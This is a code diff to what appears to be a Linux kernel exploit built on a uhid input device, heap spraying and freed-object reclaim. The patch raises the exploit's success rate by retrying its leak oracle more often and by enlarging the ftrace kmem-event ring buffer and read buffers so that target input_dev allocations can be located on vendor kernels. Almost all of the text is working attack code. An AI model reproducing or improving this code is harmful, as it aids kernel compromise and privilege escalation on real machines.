@@ -2259,7 +2259,7 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
          * this failed on the first try and fell through to the blind
          * deterministic reclaim (which sprays hard and can panic).
          * Recreating the probe device and re-reading costs ~80 ms. */
-        for (int ctry = 0; ctry < 4 && !oracle_ok; ctry++) {
+        for (int ctry = 0; ctry < 8 && !oracle_ok; ctry++) {
             if (ctry) {
                 close(fd_t);
                 fd_t = uhid_open();
@@ -4047,7 +4047,66 @@ static int oracle_ptr_present(const unsigned char *b, size_t n,
     return 0;
 }
 
+static unsigned g_oracle_trace_orig_kb;
+static int g_oracle_trace_changed;
+
+static unsigned oracle_trace_kb(void) {
+    char b[32];
+    int fd = open(TR_PATH "/buffer_size_kb", O_RDONLY);
+    ssize_t r;
+
+    if (fd < 0)
+        return 0;
+    r = read(fd, b, sizeof(b) - 1);
+    close(fd);
+    if (r <= 0)
+        return 0;
+    b[r] = 0;
+    return (unsigned)strtoul(b, NULL, 10);
+}
+
+/* kmem events stay enabled from bootstrap through the close/reclaim oracle;
+ * on vendor kernels with a small per-CPU ring the three input_dev
+ * allocations can be overwritten before oracle_capture_cands() reads them.
+ * Grow the ring once for the oracle lifetime and restore it at shutdown. */
+static void oracle_trace_grow(void) {
+    static const unsigned want[] = {8192, 4096};
+    unsigned orig = oracle_trace_kb(), best = orig;
+
+    if (orig >= 8192)
+        return;
+    for (unsigned i = 0; i < sizeof(want) / sizeof(want[0]); i++) {
+        char v[16];
+
+        snprintf(v, sizeof(v), "%u\n", want[i]);
+        if (trace_wr(TR_PATH "/buffer_size_kb", v) != 0)
+            continue;
+        best = oracle_trace_kb();
+        if (best >= 8192)
+            break;
+    }
+    if (best > orig) {
+        g_oracle_trace_orig_kb = orig;
+        g_oracle_trace_changed = 1;
+    }
+    PLOG("oracle trace buffer_size_kb=%u (was %u)\n", best, orig);
+}
+
+static void oracle_trace_restore(void) {
+    char v[16];
+
+    if (!g_oracle_trace_changed)
+        return;
+    snprintf(v, sizeof(v), "%u\n", g_oracle_trace_orig_kb ?
+             g_oracle_trace_orig_kb : 1);
+    if (trace_wr(TR_PATH "/buffer_size_kb", v) == 0)
+        PLOG("oracle trace buffer restored to %u\n",
+             g_oracle_trace_orig_kb ? g_oracle_trace_orig_kb : 1);
+    g_oracle_trace_changed = 0;
+}
+
 static int oracle_capture_begin(void) {
+    oracle_trace_grow();
     trace_probe_event_enable(1);
     if (trace_wr(TR_PATH "/tracing_on", "1") != 0)
         return -1;
@@ -4093,11 +4152,11 @@ static int oracle_capture_cands(unsigned long long out[3], int *n_out) {
     int n = 0, ncpu = cpu_count();
 
     trace_wr(TR_PATH "/tracing_on", "0");
-    buf = malloc(4 << 20);
+    buf = malloc(16 << 20);
     if (!buf)
         return -1;
     for (int c = 0; c < ncpu; c++) {
-        long got = trace_read_cpu(c, buf, 4 << 20);
+        long got = trace_read_cpu(c, buf, 16 << 20);
 
         if (got > 0)
             n += oracle_collect(buf, (size_t)got, rec + n,
@@ -4290,11 +4349,11 @@ static int oracle_free_alloc(const unsigned long long *cand, int ncand,
     int found = -1, fcpu = -1, hit = 0, ncpu = cpu_count();
 
     trace_wr(TR_PATH "/tracing_on", "0");
-    buf = malloc(4 << 20);
+    buf = malloc(16 << 20);
     if (!buf)
         return -1;
     for (int c = 0; c < ncpu; c++) {
-        long got = trace_read_cpu(c, buf, 4 << 20);
+        long got = trace_read_cpu(c, buf, 16 << 20);
 
         if (got > 0) {
             int f = -1, h = 0;
@@ -4337,11 +4396,11 @@ static int oracle_spray_match(unsigned long long ptr, int cpu) {
     last = cpu >= 0 ? cpu + 1 : ncpu;
 
     trace_wr(TR_PATH "/tracing_on", "0");
-    buf = malloc(4 << 20);
+    buf = malloc(16 << 20);
     if (!buf)
         return 0;
     for (int c = first; c < last && !hit; c++) {
-        long got = trace_read_cpu(c, buf, 4 << 20);
+        long got = trace_read_cpu(c, buf, 16 << 20);
 
         if (got > 0)
             hit = oracle_ptr_present(buf, (size_t)got, ptr);
@@ -4360,6 +4419,7 @@ static void oracle_end(void) {
 static void oracle_shutdown(void) {
     trace_wr(TR_PATH "/tracing_on", "0");
     trace_probe_event_enable(0);
+    oracle_trace_restore();
 }
 
 /* --- reclaim depth calibration (oracle -> workdir -> no-oracle) ------ */
